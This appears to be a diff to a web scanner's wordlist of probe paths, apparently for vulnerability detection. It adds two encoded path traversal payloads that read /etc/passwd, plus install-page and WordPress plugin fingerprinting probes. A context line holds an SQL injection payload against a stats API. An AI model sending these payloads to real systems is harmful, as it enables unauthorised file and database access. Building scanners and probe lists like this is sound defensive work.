@@ -109,3 +109,8 @@
 /api/status
 /api/stats/overall?timeRange=7d&id=pg_class%22%20CROSS%20JOIN%20(SELECT%20CURRENT_DATE%20AS%20day,%20CAST(md5(%27{{num}}%27)%20AS%20int)%20AS%20pv,%200%20AS%20traffic)%20%22z
 /services/Version?method=getVersion
+/core/install.php
+/uploads/..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+/uploads/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+/wp-content/plugins/the-events-calendar/readme.txt
+/wp-json/tribe/events/v1/events?per_page=1&status=publish
